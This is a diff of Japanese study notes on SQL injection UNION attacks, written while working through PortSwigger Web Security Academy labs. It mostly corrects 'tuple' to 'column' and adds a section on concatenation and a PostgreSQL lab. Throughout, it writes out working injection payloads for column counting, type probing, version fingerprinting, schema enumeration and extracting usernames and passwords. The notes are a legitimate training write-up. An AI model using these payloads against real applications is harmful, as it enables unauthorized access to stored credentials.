@@ -37,15 +37,15 @@ Pass: tekitou
 # SQL Injection Uniton Attack
 
 ## Determining the number of columns required in an SQL injection UNION attack
-unionを使うことで、クエリーに対するレスポンスのタプル数を調べることができる。
+unionを使うことで、クエリーに対するレスポンスのカラム数を調べることができる。
 
 unionは下記のように２つのselect文を結合することができるが、
-それぞれのselect文のレスポンスに含まれるタプル数が一致してなければエラーとなる。
+それぞれのselect文のレスポンスに含まれるカラム数が一致してなければエラーとなる。
 また、それぞれのレスポンスの型も一致している必要がある。
 ```SELECT a, b FROM table1 UNION SELECT c, d FROM table2```
 
 SQLiで下記のようにNULLと比較していき、
-エラーが発生しない場合のNULLの個数がレスポンスのタプル数となる。
+エラーが発生しない場合のNULLの個数がレスポンスのカラム数となる。
 ```
 ' UNION SELECT NULL--  
 ' UNION SELECT NULL,NULL--  
@@ -60,7 +60,7 @@ SQLiで下記のようにNULLと比較していき、
 
 ## Finding columns with a useful data type in an SQL injection UNION attack
 
-同様の発想で、レスポンスの型をタプルごとに推察することができる。
+同様の発想で、レスポンスの型をカラムごとに推察することができる。
 
 ```
 ' UNION SELECT 'a',NULL,NULL,NULL--  
@@ -78,17 +78,17 @@ https://ac7a1f231e01348fc07611b30004008f.web-security-academy.net/filter?categor
 ## Using an SQL injection UNION attack to retrieve interesting data
 
 下記が分かればSQLiで、秘匿情報を取得できることになる。
-- レスポンスのタプル数
+- レスポンスのカラム数
 - レスポンスの型
 - テーブル名
-- タプル名
+- カラム名
 
 ### lab
-[lab](https://portswigger.net/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables)では、テーブル名とタプル名は前提条件として与えられている。
+[lab](https://portswigger.net/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables)では、テーブル名とカラム名は前提条件として与えられている。
 
 > The database contains a different table called `users`, with columns called `username` and `password`.
 
-タプル数が2個でそれぞれが文字列なことを確かめた後、下記リクエストを投げると、
+カラム数が2個でそれぞれが文字列なことを確かめた後、下記リクエストを投げると、
 ページ内にユーザ一覧とパスワードが表示された。
 https://acbc1f071fd1f67bc0b0442b00690077.web-security-academy.net/filter?category=Gifts'+union+select+username,password+from+users-- 
 
@@ -134,10 +134,10 @@ Make the database retrieve the strings: 'Oracle Database 11g Express Edition Rel
 ```
 
 Orcleは```dual```という組み込みテーブルがあるので、
-それを使って、ＤＢのタプル数と型を調べていく。
+それを使って、ＤＢのカラム数と型を調べていく。
 
 下記のリクエストでサーバエラーとならなかったので、
-タプル2個でそれぞれ文字列なことが分かった。
+カラム2個でそれぞれ文字列なことが分かった。
 ```
 'union+select+null,null+from+dual--
 'union+select+'a','b'+from+dual--
@@ -170,7 +170,7 @@ versionを知りたい場合は、そこのnullしないとダメらしい。
 #### lab
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-querying-database-version-mysql-microsoft
 
-まずはタプル数を確認する。
+まずはカラム数を確認する。
 
 下記の形でNULLをいろいろな数で試すがすべてダメだった。
 
@@ -182,7 +182,7 @@ https://portswigger.net/web-security/sql-injection/examining-the-database/lab-qu
 
 [SQL Cheat-Sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet)のコメントを見ると、 MySQLの場合は、`--`の末尾にスペースが必要とのこと。
 
-下記のリクエストが成功したため、MySQLであること、タプルは２個必要なことがわかった。
+下記のリクエストが成功したため、MySQLであること、カラムは２個必要なことがわかった。
 ```
 'UNION+SELECT+NULL,NULL--+
 ```
@@ -207,7 +207,7 @@ MyDatabase dbo Users BASE TABLE
 MyDatabase dbo Feedback BASE TABLE
 ```
 
-- タプルの一覧取得
+- カラムの一覧取得
 ```
 SELECT * FROM information_schema.columns WHERE table_name = 'Users'
 
@@ -225,9 +225,9 @@ https://portswigger.net/web-security/sql-injection/examining-the-database/lab-li
 
 Union Atackを駆使しながら、テーブル名、カラム名を見つけ出し、管理者のアカウントにログインできればクリアとなる。
 
-まずはこのページの、レスポンスのタプル数を確認すると２個だった。Oracleではない。(コメントアウト```--```で見分けれた)
+まずはこのページの、レスポンスのカラム数を確認すると２個だった。Oracleではない。(コメントアウト```--```で見分けれた)
 
-information_schema.tablesをググると、table_nameというタプルがあることがわかるので、下記Union Attackでテーブル一覧を取得できる、。
+information_schema.tablesをググると、table_nameというカラムがあることがわかるので、下記Union Attackでテーブル一覧を取得できる、。
 ```
 https://ac8b1fc51f2c5ba2c0998fe300c70049.web-security-academy.net/filter?category=Pets%27+union+select+table_name,null+from+information_schema.tables--
 ```
@@ -273,7 +273,7 @@ https://portswigger.net/web-security/sql-injection/examining-the-database/lab-li
 
 Oracleのデータベースに対して、管理者のIDとパスワードを取得する問題
 
-タプル数は2だった。
+カラム数は2だった。
 ```
 'union+select+null,null+from+dual--+
 ```
@@ -309,6 +309,38 @@ dh22inzfycvwdj12ze45
 
 ## Retrieving multiple values within a single column
 
+クエリに対するレスポンスが1カラムの場合は、
+文字列連結を使うことで複数カラムの情報を1カラム分として取得できる。
 
+Oracleの場合は、```||```で文字列連結する。
+```
+' UNION SELECT username || '~' || password FROM users--
+```
+
+
+### lab
+
+https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-non-oracle
+
+DB名を探して、カラム名を探して管理者としてログインする問題。
+
+カラムは2個のようだ。
+```
+'union+select+null,null--
+```
+
+PostgresSQLを使っている。
+```
+'union+select+version(),null-- 
+
+PostgreSQL 11.14 (Debian 11.14-1.pgdg90+1) on x86_64-pc-linux-gnu, compiled by gcc (Debian 6.3.0-18+deb9u1) 6.3.0 20170516, 64-bit
+```
+
+
+テーブル一覧をみると```users_zmudin```テーブルが怪しい。
+```
+'union+select+table_name,null+FROM+information_schema.tables--
+users_zmudin
+```
 
 
